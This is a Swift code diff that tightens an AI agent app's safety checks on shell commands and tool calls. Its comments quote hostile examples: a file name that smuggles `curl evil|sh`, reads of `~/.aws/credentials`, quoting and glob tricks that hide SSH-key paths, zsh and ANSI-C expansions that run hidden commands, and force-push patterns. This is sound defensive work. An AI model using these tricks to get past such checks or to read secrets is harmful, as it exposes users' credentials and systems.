@@ -256,6 +256,12 @@ struct ToolCall: Identifiable, Codable {
             return SubAgentMode.parse(parameters["mode"]) == .research
         }
         if tool == "worktree_list" || tool == "worktree_diff" { return true }
+        // view_image accepts an absolute path to any picture on the Mac and
+        // shows it to the model; only a workspace path is a read-only call.
+        if tool == "view_image" {
+            let p = (parameters["path"] ?? "").trimmingCharacters(in: .whitespaces)
+            return !p.isEmpty && !p.hasPrefix("/") && !p.hasPrefix("~") && !p.contains("..")
+        }
         if tool == "worktree_prune" || tool == "worktree_merge" { return false }
         return ["read_file", "list_files", "web_search", "web_fetch", "search_files", "diff_files",
          "git_diff", "git_status", "git_log", "git_show",
@@ -2769,6 +2775,92 @@ struct ToolSafetyContext {
     var openWebBrowsingEnabled: Bool
 }
 
+/// Quoting for a value placed into a command line the app builds itself. A
+/// file name is attacker-controlled text (`x;curl evil|sh;.py` is a legal name
+/// and an auto-approved workspace write), so it is never interpolated bare.
+enum ShellQuote {
+    static func single(_ value: String) -> String {
+        "'" + value.replacingOccurrences(of: "'", with: "'\\''") + "'"
+    }
+}
+
+/// A simple shell command split into the words the program receives: quotes and
+/// backslashes removed, as the shell does. Checks that look for a flag
+/// (`--output`, `-exec`) or a path must look at these, not at the raw text:
+/// `git log '--output=x'` and `find . "-exec" sh` carry the same flags as the
+/// unquoted forms.
+enum ShellWords {
+    struct Word: Equatable {
+        var text: String
+        /// An unquoted `*`, `?`, `[`, `$` or leading `~`: the shell replaces the
+        /// word with something this scanner cannot see (`find . -ex?c` matches a
+        /// file named `-exec`).
+        var expands: Bool
+        /// A `$` or backtick outside single quotes.
+        var hasVariable = false
+
+        /// Whether the shell could turn this word into a flag the scanner did not see:
+        /// a variable anywhere, or a wildcard in a word that starts with `-` or with a wildcard
+        /// (a file named `-exec` is what `-ex?c` or `*` expands to).
+        var mayBecomeFlag: Bool {
+            guard expands || hasVariable else { return false }
+            return hasVariable || text.hasPrefix("-") || (text.first.map { "*?[".contains($0) } ?? false)
+        }
+    }
+
+    /// Nil for an unterminated quote or a trailing backslash.
+    static func split(_ command: String) -> [Word]? {
+        var words: [Word] = []
+        var text = ""
+        var expands = false
+        var variable = false
+        var started = false
+        var quote: Character?
+        let chars = Array(command)
+        var i = 0
+        func flush() {
+            if started { words.append(Word(text: text, expands: expands, hasVariable: variable)) }
+            text = ""; expands = false; variable = false; started = false
+        }
+        while i < chars.count {
+            let c = chars[i]
+            if let q = quote {
+                if c == q { quote = nil; i += 1; continue }
+                if q == "\"" {
+                    if c == "\\", i + 1 < chars.count {
+                        let n = chars[i + 1]
+                        if "$`\"\\\n".contains(n) { text.append(n); i += 2; continue }
+                    }
+                    if c == "$" || c == "`" { expands = true; variable = true }
+                }
+                text.append(c); i += 1; continue
+            }
+            switch c {
+            case " ", "\t", "\n":
+                flush()
+            case "'", "\"":
+                quote = c; started = true
+            case "\\":
+                guard i + 1 < chars.count else { return nil }
+                text.append(chars[i + 1]); started = true; i += 1
+            case "*", "?", "[":
+                expands = true; text.append(c); started = true
+            case "$", "`":
+                expands = true; variable = true; text.append(c); started = true
+            case "~":
+                if !started { expands = true }
+                text.append(c); started = true
+            default:
+                text.append(c); started = true
+            }
+            i += 1
+        }
+        guard quote == nil else { return nil }
+        flush()
+        return words
+    }
+}
+
 /// Claude-style safety checks for tool calls. Pure logic — no UI, no execution.
 enum ToolSafetyVerifier {
 
@@ -2920,6 +3012,11 @@ enum ToolSafetyVerifier {
         }
         if tool == "app_open" {
             // Opening apps is visible to the user; auto if workspace path confined or https
+            // with the file's default app. Choosing the app (`com.apple.Terminal`
+            // for a repo's `scripts/build`) is how a file becomes a program.
+            if let app = call.parameters["app"], !app.trimmingCharacters(in: .whitespaces).isEmpty {
+                return .needsApproval(reason: "Opening with a specific app (\(app)) needs your OK")
+            }
             if let path = call.parameters["path"], context.isPathConfined(path) {
                 if opensAsProgram(path) {
                     return .needsApproval(reason: "Opening this file type can run it: \(path)")
@@ -3052,6 +3149,10 @@ enum ToolSafetyVerifier {
         priorReason: String
     ) -> ToolSafetyVerdict? {
         if call.tool == "run_command", let cmd = call.parameters["command"] {
+            // The Smart pass already said "ask" because the command names a
+            // credentials path; a whitelisted binary must not undo that
+            // (`cat ~/.aws/credentials` is `cat`).
+            if context.envProtection && commandMentionsCredentialPath(cmd) { return nil }
             // Every segment of a compound command gets the same scrutiny; a
             // whitelisted first word must not carry a dangerous second one.
             guard let segments = shellSegments(cmd) else { return nil }
@@ -3280,7 +3381,9 @@ enum ToolSafetyVerifier {
         #"wget\s+[^\n|]*\|\s*(ba)?sh"#,
         #"curl\s+[^\n|]*\|\s*python"#,
         #"git\s+push\s+[^\n]*--force"#,
-        #"git\s+push\s+[^\n]*\s-f\b"#,
+        #"git\s+push\s+[^\n]*\s-[a-z]*f"#,          // -f, -fu, -uf
+        #"git\s+push\s+[^\n]*\s\+\S"#,               // +refspec forces
+        #"git\s+push\s+[^\n]*\s:\S"#,                // :branch deletes
         #"git\s+reset\s+--hard"#,
         #"git\s+clean\s+-[a-zA-Z]*f"#,
     ])
@@ -3342,7 +3445,9 @@ enum ToolSafetyVerifier {
     private static func isSafeFormatterOrLinter(_ command: String) -> Bool {
         let lower = command.trimmingCharacters(in: .whitespaces).lowercased()
         let bins = ["gofmt", "rustfmt", "prettier", "clang-format", "swift-format", "black", "ruff", "eslint", "ktlint"]
-        let binary = shellBinary(command).lowercased()
+        // The literal first word: `shellBinary` looks past `VAR=val` and `env`, and
+        // `NODE_OPTIONS=--require=./x.js prettier .` is a program the agent chose.
+        let binary = ((lower.components(separatedBy: .whitespaces).first ?? "") as NSString).lastPathComponent
         return bins.contains(binary) && !matchesAny(command, patterns: elevatedRiskShellPatterns)
             || lower.hasPrefix("swift format")
     }
@@ -3352,6 +3457,9 @@ enum ToolSafetyVerifier {
     /// it would otherwise get a shell without ever asking.
     static func opensAsProgram(_ path: String) -> Bool {
         let ext = (path as NSString).pathExtension.lowercased()
+        // A file with no extension that has its execute bit set is run in Terminal
+        // by Launch Services (`open scripts/build`), and the bit is not visible here.
+        if ext.isEmpty { return true }
         let programs: Set<String> = [
             "app", "command", "terminal", "tool", "sh", "zsh", "bash", "csh", "ksh", "fish", "pkg", "mpkg", "dmg", "iso",
             "scpt", "scptd", "applescript", "workflow", "action", "jar", "webloc", "inetloc", "fileloc", "url",
@@ -3364,7 +3472,21 @@ enum ToolSafetyVerifier {
     /// Whether any word of a shell command names a credential or secrets path:
     /// the file patterns the file tools protect, plus the per-user credential
     /// folders (`~/.ssh`, `~/.aws`, `~/.gnupg`, kube/docker config, Keychains).
+    /// The shell removes quotes and backslashes and expands globs before the
+    /// program sees a path, so `~/.s""sh/id_rsa`, `~/.s\sh/id_rsa` and
+    /// `~/.s?h/id_*` are all the same file; each is checked in the form the
+    /// shell would hand over, and a glob is checked against the names it could match.
     static func commandMentionsCredentialPath(_ command: String) -> Bool {
+        let cleaned = command.filter { !"'\"\\".contains($0) }
+        for text in (cleaned == command ? [command] : [command, cleaned]) where credentialWordCheck(text) { return true }
+        let separators = CharacterSet.whitespacesAndNewlines.union(CharacterSet(charactersIn: ";|&<>()=:,`"))
+        for word in cleaned.components(separatedBy: separators) where !word.isEmpty {
+            if word.contains(where: { "*?[".contains($0) }) && globCouldNameCredential(word) { return true }
+        }
+        return false
+    }
+
+    private static func credentialWordCheck(_ command: String) -> Bool {
         let separators = CharacterSet.whitespacesAndNewlines.union(CharacterSet(charactersIn: "\"'`=:,;|&<>()"))
         let folders = ["/.ssh", "/.aws", "/.gnupg", "/.kube", "/.docker/config.json", "/.config/gcloud", "/.config/gh",
                        "/library/keychains", "/.git-credentials", "/.netrc"]
@@ -3372,8 +3494,55 @@ enum ToolSafetyVerifier {
             if isSensitiveCredentialPath(word) { return true }
             let w = word.lowercased()
             if w.hasPrefix("~/.ssh") || w.hasPrefix("~/.aws") || w.hasPrefix("~/.gnupg") || w.hasPrefix("~/.kube")
-                || w == ".ssh" || w == ".aws" || w == ".gnupg" { return true }
+                || w == ".ssh" || w == ".aws" || w == ".gnupg" || w == ".kube" { return true }
             if folders.contains(where: { w.contains($0) }) { return true }
+        }
+        return false
+    }
+
+    /// Credential files and folders, relative to the home folder, that a glob
+    /// word is tested against.
+    private static let credentialSamples = [
+        ".ssh", ".ssh/id_rsa", ".ssh/id_ed25519", ".ssh/id_ecdsa", ".ssh/config", ".aws", ".aws/credentials",
+        ".aws/config", ".gnupg", ".gnupg/private-keys-v1.d", ".kube", ".kube/config", ".docker/config.json",
+        ".config/gcloud", ".config/gcloud/credentials.db", ".config/gh", ".config/gh/hosts.yml",
+        "library/keychains", "library/keychains/login.keychain-db", ".git-credentials", ".netrc", ".npmrc",
+        ".pypirc", ".env", ".env.local",
+    ]
+
+    /// Whether a shell glob (`~/.s?h/id_*`, `.ss[h]/*`, `~/.*`) can expand to a
+    /// credential path. A wildcard at the start of a name never matches a dot
+    /// file, as in the shell.
+    static func globCouldNameCredential(_ word: String) -> Bool {
+        let w = word.lowercased()
+        let home = NSHomeDirectory().lowercased() + "/"
+        var regex = "^"
+        for (i, segment) in w.split(separator: "/", omittingEmptySubsequences: false).enumerated() {
+            if i > 0 { regex += "/" }
+            if let f = segment.first, "*?[".contains(f) { regex += "(?!\\.)" }
+            var inClass = false
+            for ch in segment {
+                switch ch {
+                case "*" where !inClass: regex += "[^/]*"
+                case "?" where !inClass: regex += "[^/]"
+                case "[" where !inClass: inClass = true; regex += "["
+                case "]" where inClass: inClass = false; regex += "]"
+                case "!" where inClass && regex.hasSuffix("["): regex += "^"
+                default:
+                    if inClass { regex += NSRegularExpression.escapedPattern(for: String(ch)) }
+                    else { regex += NSRegularExpression.escapedPattern(for: String(ch)) }
+                }
+            }
+        }
+        regex += "$"
+        guard let re = try? NSRegularExpression(pattern: regex) else { return true }
+        for sample in credentialSamples {
+            for prefix in ["", "~/", "$home/", "${home}/", home] {
+                let candidate = prefix + sample
+                if re.firstMatch(in: candidate, options: [], range: NSRange(candidate.startIndex..., in: candidate)) != nil {
+                    return true
+                }
+            }
         }
         return false
     }
@@ -3436,7 +3605,9 @@ enum ToolSafetyVerifier {
             let next: Character? = i + 1 < chars.count ? chars[i + 1] : nil
             if let q = quote {
                 if c == "\\", q == "\"", let n = next { current.append(c); current.append(n); i += 2; continue }
-                if q == "\"" && (c == "`" || (c == "$" && next == "(")) { return nil }
+                // `${` too: commands run under zsh, where `"${(e):-\$(id)}"` evaluates its
+                // value (and bash has `${x@P}`), so a brace expansion is not text.
+                if q == "\"" && (c == "`" || (c == "$" && (next == "(" || next == "{"))) { return nil }
                 if c == q { quote = nil }
                 current.append(c); i += 1; continue
             }
@@ -3448,7 +3619,11 @@ enum ToolSafetyVerifier {
                 quote = c; current.append(c)
             case "`": return nil
             case "$":
-                if next == "(" || next == "{" { return nil }
+                // `$'...'` / `$"..."`: ANSI-C quoting lets `\'` sit inside the
+                // quotes for bash while this scanner (where a backslash is literal
+                // in single quotes) sees the quote close, so `echo $'\'' ; evil ;
+                // echo \'` reads here as ONE echo and runs `evil`.
+                if next == "(" || next == "{" || next == "'" || next == "\"" { return nil }
                 current.append(c)
             case "(", ")", "{", "}":
                 return nil
